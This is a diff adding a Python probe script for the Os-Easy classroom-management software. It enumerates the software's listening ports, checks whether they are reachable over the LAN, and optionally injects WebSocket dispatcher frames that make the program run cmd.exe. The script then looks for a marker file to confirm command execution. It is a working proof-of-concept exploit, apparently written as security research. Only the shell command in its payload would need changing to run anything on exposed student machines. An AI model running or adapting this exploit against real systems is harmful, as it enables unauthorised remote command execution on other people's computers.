@@ -1,0 +1,445 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""Os-Easy listener / bind-address / injection probe.
+
+Runs on a GitHub Actions windows runner *after* Student.exe has been started.
+
+Goals
+-----
+1. Enumerate every TCP/UDP listener owned by the running Os-Easy processes.
+2. For each listening TCP port decide whether the socket is bound to
+   INADDR_ANY (0.0.0.0 = wildcard) or loopback-only, *from inside one runner*,
+   by connecting to the machine's own LAN address:
+        wildcard bind  -> LAN connect succeeds
+        loopback bind  -> LAN connect fails, 127.0.0.1 connect succeeds
+3. Optionally do a WebSocket upgrade against each reachable port and push
+   candidate dispatcher frames, to see whether an externally reachable port
+   actually feeds the teacher-message dispatcher (cmd 0x0d -> systemoper).
+
+Everything is written to <out>/ as both JSON and readable text.
+"""
+
+import base64
+import json
+import os
+import socket
+import struct
+import subprocess
+import sys
+import time
+
+OUT = sys.argv[1] if len(sys.argv) > 1 else "."
+INJECT = "--inject" in sys.argv
+
+INTEREST = [5039, 5099, 9030, 9002, 9004, 8045, 9003, 9005]
+
+MARKER_NAMES = ["oe_inject_marker.txt"]
+
+OE_PROC_HINTS = (
+    "student", "teacher", "multiclient", "screenrender", "multirender",
+    "mmpc", "lisshelper", "scr", "sharedesktop", "audiorepeater",
+    "mediasender", "filetransfer", "client_console",
+)
+
+
+# --------------------------------------------------------------------------- #
+# helpers
+# --------------------------------------------------------------------------- #
+def log(msg):
+    print(msg, flush=True)
+
+
+def write(name, data):
+    path = os.path.join(OUT, name)
+    mode = "w"
+    enc = "utf-8"
+    if isinstance(data, (bytes, bytearray)):
+        mode, enc = "wb", None
+    with open(path, mode, encoding=enc, errors="replace") as fh:
+        fh.write(data)
+    log("wrote %s (%d)" % (path, len(data)))
+
+
+def lan_ips():
+    """Best-effort list of this machine's non-loopback IPv4 addresses."""
+    ips = []
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect(("8.8.8.8", 53))          # no packet is actually sent
+            ip = s.getsockname()[0]
+            if ip and not ip.startswith("127."):
+                ips.append(ip)
+        finally:
+            s.close()
+    except OSError as exc:
+        log("lan_ips: primary probe failed: %s" % exc)
+    try:
+        for info in socket.getaddrinfo(socket.gethostname(), None, socket.AF_INET):
+            ip = info[4][0]
+            if ip not in ips and not ip.startswith("127."):
+                ips.append(ip)
+    except OSError as exc:
+        log("lan_ips: hostname probe failed: %s" % exc)
+    return ips
+
+
+def process_map():
+    """pid -> image name, via tasklist CSV."""
+    try:
+        res = subprocess.run(
+            ["tasklist", "/FO", "CSV", "/NH"],
+            capture_output=True, text=True, errors="replace",
+        )
+    except OSError as exc:
+        log("tasklist failed: %s" % exc)
+        return {}
+    out = {}
+    for line in res.stdout.splitlines():
+        line = line.strip()
+        if not line.startswith('"'):
+            continue
+        parts = [p.strip('"') for p in line.split('","')]
+        if len(parts) < 2:
+            continue
+        pid = parts[1].strip()
+        if pid.isdigit():
+            out[int(pid)] = parts[0]
+    return out
+
+
+def netstat_rows():
+    """Parse `netstat -ano` into structured rows."""
+    try:
+        res = subprocess.run(
+            ["netstat", "-ano"],
+            capture_output=True, text=True, errors="replace",
+        )
+    except OSError as exc:
+        log("netstat failed: %s" % exc)
+        return []
+    rows = []
+    for line in res.stdout.splitlines():
+        f = line.split()
+        if len(f) < 4:
+            continue
+        proto = f[0].upper()
+        if proto not in ("TCP", "UDP"):
+            continue
+        pid = f[-1]
+        if not pid.isdigit():
+            continue
+        local = f[1]
+        addr, sep, port = local.rpartition(":")
+        if not sep:
+            continue
+        rows.append({
+            "proto": proto,
+            "local": local,
+            "addr": addr,
+            "port": int(port) if port.isdigit() else -1,
+            "pid": int(pid),
+            "state": f[3] if proto == "TCP" and len(f) >= 5 else "",
+            "raw": line.strip(),
+        })
+    return rows
+
+
+def tcp_connect(host, port, timeout=3.0):
+    t0 = time.time()
+    try:
+        sock = socket.create_connection((host, port), timeout=timeout)
+        sock.close()
+        return True, round(time.time() - t0, 3), ""
+    except OSError as exc:
+        return False, round(time.time() - t0, 3), str(exc)
+
+
+# --------------------------------------------------------------------------- #
+# websocket probe
+# --------------------------------------------------------------------------- #
+def ws_handshake(host, port, path="/", timeout=5.0):
+    """Return (socket_or_None, response_text, error)."""
+    try:
+        sock = socket.create_connection((host, port), timeout=timeout)
+    except OSError as exc:
+        return None, "", "connect: %s" % exc
+    try:
+        key = base64.b64encode(os.urandom(16)).decode()
+        req = (
+            "GET %s HTTP/1.1\r\n"
+            "Host: %s:%d\r\n"
+            "Upgrade: websocket\r\n"
+            "Connection: Upgrade\r\n"
+            "Sec-WebSocket-Key: %s\r\n"
+            "Sec-WebSocket-Version: 13\r\n"
+            "\r\n" % (path, host, port, key)
+        )
+        sock.sendall(req.encode())
+        sock.settimeout(timeout)
+        buf = b""
+        while b"\r\n\r\n" not in buf and len(buf) < 65536:
+            chunk = sock.recv(4096)
+            if not chunk:
+                break
+            buf += chunk
+        return sock, buf.decode("latin-1", "replace"), ""
+    except OSError as exc:
+        try:
+            sock.close()
+        except OSError:
+            pass
+        return None, "", "handshake: %s" % exc
+
+
+def ws_send_binary(sock, payload):
+    """Send one masked binary frame (client -> server)."""
+    header = bytearray([0x82])
+    n = len(payload)
+    mask = os.urandom(4)
+    if n < 126:
+        header.append(0x80 | n)
+    elif n < 65536:
+        header.append(0x80 | 126)
+        header += struct.pack(">H", n)
+    else:
+        header.append(0x80 | 127)
+        header += struct.pack(">Q", n)
+    header += mask
+    masked = bytes(b ^ mask[i % 4] for i, b in enumerate(payload))
+    sock.sendall(bytes(header) + masked)
+
+
+def build_dispatcher_frame(cmd, f1, f2, json_text, a_seg=b""):
+    """[u32 len][u32 cmd][u32 f1][u32 f2][u32 lenA][A][JSON]"""
+    head = struct.pack("<IIII", cmd, f1, f2, len(a_seg))
+    payload = head + a_seg + json_text.encode("utf-8")
+    return struct.pack("<I", len(payload)) + payload
+
+
+def find_markers():
+    roots = []
+    for env in ("TEMP", "TMP", "USERPROFILE", "PUBLIC"):
+        val = os.environ.get(env)
+        if val:
+            roots.append(val)
+    roots.append(r"C:\Windows\Temp")
+    found = []
+    for root in roots:
+        for name in MARKER_NAMES:
+            for cand in (os.path.join(root, name),
+                         os.path.join(root, "AppData", "Local", "Temp", name)):
+                if os.path.isfile(cand):
+                    try:
+                        with open(cand, "r", encoding="utf-8", errors="replace") as fh:
+                            body = fh.read(4096)
+                    except OSError as exc:
+                        body = "<read error: %s>" % exc
+                    found.append({"path": cand, "content": body})
+    return found
+
+
+# --------------------------------------------------------------------------- #
+# main
+# --------------------------------------------------------------------------- #
+def main():
+    os.makedirs(OUT, exist_ok=True)
+    report = {"generated": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())}
+    report["lan_ips"] = lan_ips()
+    log("LAN IPs: %s" % report["lan_ips"])
+
+    procs = process_map()
+    rows = netstat_rows()
+    log("netstat rows: %d, processes seen: %d" % (len(rows), len(procs)))
+
+    # annotate + filter to Os-Easy related listeners
+    annotated = []
+    for row in rows:
+        name = procs.get(row["pid"], "?")
+        row = dict(row)
+        row["proc"] = name
+        row["oe"] = any(h in name.lower() for h in OE_PROC_HINTS)
+        annotated.append(row)
+
+    listeners = [r for r in annotated if r["state"] == "LISTENING"]
+    oe_listeners = [r for r in listeners if r["oe"]]
+    report["oe_processes"] = sorted(
+        {p: n for p, n in procs.items() if any(h in n.lower() for h in OE_PROC_HINTS)}.items()
+    )
+    report["all_listener_count"] = len(listeners)
+    report["oe_listeners"] = sorted(oe_listeners, key=lambda r: (r["proto"], r["port"]))
+    report["all_oe_rows"] = sorted(
+        [r for r in annotated if r["oe"]], key=lambda r: (r["proto"], r["port"])
+    )
+
+    # focused view of ports we care about, whoever owns them
+    focused = []
+    for row in annotated:
+        if row["proc"] == "System" or row["proc"] == "Idle":
+            continue
+        if row["port"] in INTEREST:
+            focused.append(row)
+    report["interest_ports"] = sorted(focused, key=lambda r: (r["port"], r["local"]))
+
+    # ---- bind-address classification ------------------------------------- #
+    tcp_ports = sorted({r["port"] for r in oe_listeners if r["proto"] == "TCP"})
+    report["tcp_ports_owned_by_oe"] = tcp_ports
+    log("TCP ports owned by Os-Easy: %s" % tcp_ports)
+
+    classifications = []
+    for port in tcp_ports:
+        loop_ok, loop_dt, loop_err = tcp_connect("127.0.0.1", port)
+        entry = {
+            "port": port,
+            "loopback": {"ok": loop_ok, "secs": loop_dt, "err": loop_err},
+            "lan": [],
+        }
+        for ip in report["lan_ips"]:
+            ok, dt, err = tcp_connect(ip, port)
+            entry["lan"].append({"ip": ip, "ok": ok, "secs": dt, "err": err})
+        lan_any_ok = any(x["ok"] for x in entry["lan"])
+        if loop_ok and lan_any_ok:
+            entry["bind"] = "WILDCARD (0.0.0.0) - reachable from other hosts"
+        elif loop_ok:
+            entry["bind"] = "LOOPBACK-ONLY (127.0.0.1) - not reachable remotely"
+        elif lan_any_ok:
+            entry["bind"] = "LAN-ONLY (unusual)"
+        else:
+            entry["bind"] = "NOT-ACCEPTING (listening but no accept / firewall)"
+        classifications.append(entry)
+        log("port %-5d %s" % (port, entry["bind"]))
+    report["bind_classification"] = classifications
+
+    # ---- websocket + injection ------------------------------------------- #
+    ws_results = []
+    inject_results = []
+    if INJECT:
+        lan = report["lan_ips"][0] if report["lan_ips"] else "127.0.0.1"
+        targets = [p for p, e in zip(tcp_ports, classifications)
+                   if e["loopback"]["ok"]]
+        log("WS probe targets: %s" % targets)
+        for port in targets:
+            for host_label, host in (("127.0.0.1", "127.0.0.1"), ("lan", lan)):
+                sock, resp, err = ws_handshake(host, port)
+                first = resp.split("\r\n")[0] if resp else ""
+                ws_results.append({
+                    "port": port, "via": host_label, "host": host,
+                    "status_line": first, "response_head": resp[:2000], "err": err,
+                })
+                log("ws %s:%d -> %r %s" % (host, port, first, err))
+                if sock is None:
+                    continue
+                if "101" not in first:
+                    sock.close()
+                    continue
+
+                para = 'echo PWNED> %TEMP%\\oe_inject_marker.txt'
+                payload_json = json.dumps(
+                    {"Path": r"C:\Windows\System32\cmd.exe",
+                     "Para": para, "Tag": 0}, separators=(",", ":"))
+                variants = [
+                    ("cmd0d f0 json_in_tail_A_empty", 0x0D, 0, 0, b"", False),
+                    ("cmd0d f0 json_in_A",            0x0D, 0, 0, payload_json.encode(), True),
+                    ("cmd0d f1 json_in_tail_A_empty", 0x0D, 1, 0, b"", False),
+                    ("cmd0d f0f0 raw_json_only",      0x0D, 0, 0, None, None),
+                ]
+                for label, cmd, f1, f2, a_seg, in_a in variants:
+                    try:
+                        if a_seg is None:                       # bare JSON, no header
+                            frame = json.dumps(
+                                {"Path": r"C:\Windows\System32\cmd.exe",
+                                 "Para": para, "Tag": 0}).encode()
+                        else:
+                            tail = "" if in_a else payload_json
+                            frame = build_dispatcher_frame(cmd, f1, f2, tail, a_seg)
+                        ws_send_binary(sock, frame)
+                        time.sleep(1.2)
+                        marks = find_markers()
+                        inject_results.append({
+                            "port": port, "via": host_label, "variant": label,
+                            "frame_len": len(frame),
+                            "frame_hex_head": frame[:64].hex(),
+                            "marker_found": bool(marks), "markers": marks,
+                        })
+                        log("inject %s:%d %-30s marker=%s"
+                            % (host, port, label, bool(marks)))
+                        if marks:
+                            break
+                    except OSError as exc:
+                        inject_results.append({
+                            "port": port, "via": host_label, "variant": label,
+                            "err": str(exc),
+                        })
+                        log("inject %s:%d %s failed: %s" % (host, port, label, exc))
+                try:
+                    sock.close()
+                except OSError:
+                    pass
+    else:
+        log("injection skipped (pass --inject to enable)")
+
+    report["websocket_probe"] = ws_results
+    report["injection"] = inject_results
+    report["markers"] = find_markers()
+
+    # ---- render text ------------------------------------------------------ #
+    lines = []
+    a = lines.append
+    a("=" * 78)
+    a("Os-Easy listener / bind-address report")
+    a("=" * 78)
+    a("LAN IPs: %s" % ", ".join(report["lan_ips"]) or "(none)")
+    a("")
+    a("Os-Easy processes seen (%d):" % len(report["oe_processes"]))
+    for pid, name in report["oe_processes"]:
+        a("    pid=%-6d %s" % (pid, name))
+    a("")
+    a("--- Os-Easy owned LISTENING sockets (%d) ---" % len(oe_listeners))
+    for r in report["oe_listeners"]:
+        a("    %-4s %-24s pid=%-6d %s" % (r["proto"], r["local"], r["pid"], r["proc"]))
+    a("")
+    a("--- ports of interest, any owner ---")
+    for r in report["interest_ports"]:
+        a("    %-4s %-24s pid=%-6d %s %s"
+          % (r["proto"], r["local"], r["pid"], r["proc"], r["state"]))
+    a("")
+    a("--- bind classification (wildcard vs loopback) ---")
+    for e in classifications:
+        a("    port %-5d %s" % (e["port"], e["bind"]))
+        a("        loopback  ok=%-5s %ss %s"
+          % (e["loopback"]["ok"], e["loopback"]["secs"], e["loopback"]["err"]))
+        for x in e["lan"]:
+            a("        lan %-15s ok=%-5s %ss %s"
+              % (x["ip"], x["ok"], x["secs"], x["err"]))
+    if ws_results:
+        a("")
+        a("--- websocket probe ---")
+        for w in ws_results:
+            a("    %s:%s -> %r %s"
+              % (w["via"], w["port"], w["status_line"], w.get("err", "")))
+    if inject_results:
+        a("")
+        a("--- injection attempts ---")
+        for i in inject_results:
+            a("    %s:%s %-32s marker=%-5s %s"
+              % (i.get("via"), i.get("port"), i.get("variant"),
+                 i.get("marker_found"), i.get("err", "")))
+    if report["markers"]:
+        a("")
+        a("!!! MARKERS FOUND (command execution confirmed) !!!")
+        for m in report["markers"]:
+            a("    %s => %r" % (m["path"], m["content"]))
+    a("")
+    a("=" * 78)
+
+    text = "\n".join(lines)
+    log("")
+    log(text)
+
+    write("report.json", json.dumps(report, indent=2, ensure_ascii=False))
+    write("report.txt", text + "\n")
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
